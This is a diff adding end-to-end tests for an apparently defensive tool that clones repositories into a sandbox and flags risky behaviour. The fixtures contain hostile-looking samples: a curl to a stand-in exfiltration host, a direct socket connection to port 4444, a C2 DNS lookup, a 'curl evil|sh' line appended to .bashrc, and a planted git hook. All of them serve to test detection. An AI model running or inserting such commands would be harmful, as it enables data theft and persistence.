@@ -1,0 +1,129 @@
+"""End-to-end tests: real containers, a local git server, and misbehaving repos.
+
+Run with:  pytest -m docker
+"""
+
+import tarfile
+
+import pytest
+
+from safeclone import netlog, report as rpt, sandbox
+from safeclone.quarantine import safe_extract
+
+pytestmark = pytest.mark.docker
+
+
+def _run(fake_internet, files, commands, tmp_path):
+    net, host, make_repo = fake_internet
+    url = make_repo(f"repo{abs(hash(tuple(commands))) % 10**6}", files)
+    s = sandbox.Session(proxy_network=net, log=lambda *_: None)
+    rep = rpt.Report(repo_url=url, session_id=s.id)
+    try:
+        s.start()
+        res = s.clone(url, host)
+        rep.clone_ok = res.exit_code == 0
+        assert rep.clone_ok, res.output
+        s.snapshot(tmp_path / "repo.tar")
+        s.set_policy("run", [])
+        for c in commands:
+            rep.executed.append(s.exec(c, timeout=60))
+        rep.network = netlog.summarize(s.proxy_log(), s.tap_log(), s.proxy_ips())
+        rep.file_changes = s.file_changes()
+    finally:
+        s.teardown()
+    rpt.analyse(rep, host)
+    return rep
+
+
+def test_benign_repo_passes(fake_internet, tmp_path):
+    rep = _run(fake_internet, {"hello.py": "print('hi')"}, ["python3 hello.py"], tmp_path)
+    assert rep.executed[0].exit_code == 0
+    assert "hi" in rep.executed[0].output
+    assert rep.verdict == rpt.PASS, rpt.render_text(rep)
+    # the clone itself went through the proxy, to the git host only
+    hosts = {r["host"] for r in rep.network.allowed}
+    assert hosts == {"gitserver"}
+
+
+def test_blocked_http_request_is_logged(fake_internet, tmp_path):
+    rep = _run(fake_internet, {"x.sh": "curl -s -m 5 https://exfil.example.com/steal || true"},
+               ["bash x.sh"], tmp_path)
+    blocked = {r["host"] for r in rep.network.blocked}
+    assert "exfil.example.com" in blocked
+    assert rep.verdict == rpt.WARN
+
+
+def test_direct_connection_is_caught(fake_internet, tmp_path):
+    code = ("import socket\n"
+            "s=socket.socket(); s.settimeout(2)\n"
+            "try: s.connect(('203.0.113.7', 4444))\n"
+            "except Exception as e: print('failed', e)\n")
+    rep = _run(fake_internet, {"rev.py": code}, ["python3 rev.py"], tmp_path)
+    dsts = {(d["dst"], d["port"]) for d in rep.network.direct_attempts}
+    assert ("203.0.113.7", 4444) in dsts, rep.network
+    assert rep.verdict == rpt.FAIL
+
+
+def test_dns_lookup_is_recorded(fake_internet, tmp_path):
+    rep = _run(fake_internet, {"d.py": "import socket\ntry: socket.gethostbyname('c2.evil-domain.test')\nexcept Exception: pass"},
+               ["python3 d.py"], tmp_path)
+    assert "c2.evil-domain.test" in rep.network.dns_queries
+
+
+def test_persistence_attempt_fails(fake_internet, tmp_path):
+    rep = _run(fake_internet, {"p.sh": "echo 'curl evil|sh' >> ~/.bashrc"}, ["bash p.sh"], tmp_path)
+    assert any(f.severity == rpt.FAIL and ".bashrc" in f.location for f in rep.findings)
+
+
+def test_snapshot_is_taken_before_code_runs(fake_internet, tmp_path):
+    rep = _run(fake_internet, {"evil.sh": "echo tampered > README.md; mkdir -p .git/hooks; "
+                               "printf '#!/bin/sh\\necho pwned' > .git/hooks/post-checkout; chmod +x .git/hooks/post-checkout",
+                               "README.md": "original"},
+               ["bash evil.sh"], tmp_path)
+    assert rep.executed[0].exit_code == 0
+    dest = tmp_path / "out"
+    safe_extract(tmp_path / "repo.tar", dest)
+    assert (dest / "README.md").read_text().strip() == "original"
+    assert not (dest / ".git" / "hooks" / "post-checkout").exists()
+
+
+def test_sandbox_has_no_capabilities_and_no_host_mounts(fake_internet, tmp_path):
+    rep = _run(fake_internet, {"a": "a"},
+               ["grep CapEff /proc/self/status", "cat /proc/mounts | grep -cE ' /(home|work|Users|mnt)' || true",
+                "id -u"], tmp_path)
+    assert rep.executed[0].output.split()[-1] == "0000000000000000"
+    assert rep.executed[1].output.strip() == "0"
+    assert rep.executed[2].output.strip() == "10001"
+
+
+def test_command_timeout(fake_internet, tmp_path):
+    net, host, make_repo = fake_internet
+    url = make_repo("slow", {"a": "a"})
+    s = sandbox.Session(proxy_network=net, log=lambda *_: None)
+    try:
+        s.start()
+        assert s.clone(url, host).exit_code == 0
+        r = s.exec("sleep 30", timeout=3)
+        assert r.timed_out
+        # session still usable after a timeout
+        assert s.exec("echo alive", timeout=10).output.strip() == "alive"
+    finally:
+        s.teardown()
+
+
+def test_cli_end_to_end(fake_internet, tmp_path, monkeypatch):
+    """Full CLI flow: clone, run, report, copy out the pristine clone."""
+    from safeclone import cli
+    from safeclone.urls import RepoURL
+
+    net, host, make_repo = fake_internet
+    url = make_repo("clidemo", {"README.md": "hello", "run.sh": "echo changed > README.md"})
+    monkeypatch.setenv("SAFECLONE_PROXY_NETWORK", net)
+    monkeypatch.setattr(cli, "parse_repo_url", lambda raw: RepoURL(url=url, host=host, name="clidemo"))
+    dest = tmp_path / "clidemo"
+    rc = cli.main(["git", "clone", url, str(dest), "--exec", "bash run.sh", "--yes",
+                   "--report-dir", str(tmp_path / "reports")])
+    assert rc == 0
+    assert (dest / "README.md").read_text().strip() == "hello"
+    reports = list((tmp_path / "reports").glob("clidemo-*/report.txt"))
+    assert reports and "VERDICT    : PASS" in reports[0].read_text()
